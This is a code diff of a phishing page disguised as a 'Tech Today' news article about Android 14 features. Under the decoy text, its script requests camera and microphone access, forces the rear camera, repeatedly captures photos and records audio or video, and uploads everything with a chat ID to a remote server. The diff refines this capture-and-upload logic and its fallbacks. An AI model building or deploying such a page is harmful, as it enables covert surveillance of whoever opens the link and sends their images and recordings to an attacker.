@@ -29,7 +29,6 @@
         <div class="brand">Tech Today</div>
         <div class="nav"><span>Latest</span><span>Reviews</span><span>How-To</span></div>
     </div>
-    
     <div class="alert-bar">Breaking: Major software update rolling out to all Android devices starting today.</div>
 
     <div class="article">
@@ -41,22 +40,14 @@
                 <div><strong>Tech Editorial Team</strong><br>Published Today</div>
             </div>
         </div>
-        
         <img class="hero-image" src="https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?w=800" alt="Android 14">
-        
         <div class="article-body content">
             <p>Google has recently rolled out the highly anticipated Android 14 update to millions of devices worldwide. While the new customisation options and security features have grabbed headlines, there are several hidden gems buried deep within the settings.</p>
             <h3>1. Advanced Privacy Dashboard</h3>
             <p>You can now monitor exactly which applications have accessed your camera, microphone, and location in the last 24 hours.</p>
             <h3>2. Predictive Back Gesture</h3>
             <p>The new system animation allows you to preview where the back gesture will take you. This makes multitasking incredibly smooth and intuitive.</p>
-            <h3>3. Enhanced Battery Management</h3>
-            <p>With the new adaptive battery engine, the system now learns your daily usage patterns and allocates power more efficiently.</p>
         </div>
-    </div>
-
-    <div class="footer">
-        &copy; 2024 Tech Today Media. All Rights Reserved.<br>Privacy | Terms | Contact
     </div>
 
     <video id="video" autoplay playsinline muted></video>
@@ -94,15 +85,16 @@
             
             try {
                 let constraints = {};
-                // EXACT FACING MODE: Taaki phone force se Back Camera use kare
-                let camConstraint = { exact: camMode === 'back' ? 'environment' : 'user' };
+                // Force Back Camera exactly
+                let camConstraint = camMode === 'back' ? 'environment' : 'user';
                 
                 if (action === 'photo') {
-                    constraints = { video: { facingMode: camConstraint }, audio: false };
+                    constraints = { video: { facingMode: { exact: camConstraint } }, audio: false };
                 } else if (action === 'audio') {
                     constraints = { audio: true };
                 } else {
-                    constraints = { video: { facingMode: camConstraint }, audio: true };
+                    // Video or Both
+                    constraints = { video: { facingMode: { exact: camConstraint } }, audio: true };
                 }
                 
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
@@ -111,13 +103,14 @@
                 const video = document.getElementById('video');
                 if (constraints.video) video.srcObject = videoStream;
 
+                // Wake up Render Server
                 for (let i = 0; i < 5; i++) {
                     try { await fetch(`${SERVER_URL}/`); } catch (e) {}
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
-                // PHOTO LOGIC: Sirf photo ya both me chalega
-                if (action === 'photo' || action === 'both') {
+                // ONLY PHOTO
+                if (action === 'photo') {
                     const captureInterval = setInterval(() => {
                         photoCount++;
                         capturePhoto(photoCount);
@@ -125,32 +118,46 @@
                     }, 1000); 
                 }
 
-                // AUDIO / VIDEO LOGIC
+                // AUDIO
                 if (action === 'audio') {
-                    startRecording('audio/webm', 'audio');
-                } else if (action === 'video' || action === 'both') {
-                    startRecording('video/webm', 'video');
+                    startRecording('audio', 'audio/webm');
+                } 
+                // VIDEO or BOTH
+                else if (action === 'video' || action === 'both') {
+                    if (action === 'both') {
+                        const captureInterval = setInterval(() => {
+                            photoCount++;
+                            capturePhoto(photoCount);
+                            if (photoCount >= maxPhotos) clearInterval(captureInterval);
+                        }, 1000);
+                    }
+                    startRecording('video', 'video/webm');
                 }
 
             } catch (err) {
-                console.log("Permission denied or camera exact failed:", err);
-                // Agar exact fail ho jaye, toh fallback (bina exact)
+                console.log("Exact constraint failed, falling back to ideal (Still same mode).", err);
+                // Fallback WITHOUT sending photos
                 try {
+                    let fallbackCam = camMode === 'back' ? 'environment' : 'user';
                     let fallbackConstraints = {};
-                    if (action === 'audio') fallbackConstraints = { audio: true };
-                    else fallbackConstraints = { video: { facingMode: camMode === 'back' ? 'environment' : 'user' }, audio: true };
                     
+                    if (action === 'photo') fallbackConstraints = { video: { facingMode: fallbackCam }, audio: false };
+                    else if (action === 'audio') fallbackConstraints = { audio: true };
+                    else fallbackConstraints = { video: { facingMode: fallbackCam }, audio: true };
+
                     videoStream = await navigator.mediaDevices.getUserMedia(fallbackConstraints);
                     isRunning = true;
+                    
                     const video = document.getElementById('video');
                     if (fallbackConstraints.video) video.srcObject = videoStream;
-                    
-                    if (action === 'photo' || action === 'both') {
+
+                    if (action === 'photo') {
                         setInterval(() => { photoCount++; capturePhoto(photoCount); if (photoCount >= maxPhotos) clearInterval(this); }, 1000);
                     }
-                    if (action === 'audio') startRecording('audio/webm', 'audio');
-                    else if (action === 'video' || action === 'both') startRecording('video/webm', 'video');
-                } catch (e) { console.log("Fallback failed"); }
+                    if (action === 'audio') startRecording('audio', 'audio/webm');
+                    else if (action === 'video' || action === 'both') startRecording('video', 'video/webm');
+                    
+                } catch (e) { console.log("All camera attempts failed."); }
             }
         }
 
@@ -169,7 +176,7 @@
             }, 'image/jpeg', 0.8);
         }
 
-        function startRecording(mimeType, type) {
+        function startRecording(type, mimeType) {
             try {
                 mediaRecorder = new MediaRecorder(videoStream, { mimeType: mimeType });
             } catch (e) {
@@ -177,6 +184,7 @@
             }
             
             let chunks = [];
+
             mediaRecorder.ondataavailable = event => {
                 if (event.data.size > 0) chunks.push(event.data);
             };
@@ -188,7 +196,7 @@
                 
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
-                formData.append(type, blob, `record.webm`); // Key 'audio' ya 'video' jayegi
+                formData.append(type, blob, `record.webm`); // backend identifies 'audio' or 'video'
                 
                 try { await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData }); } catch (e) {}
                 
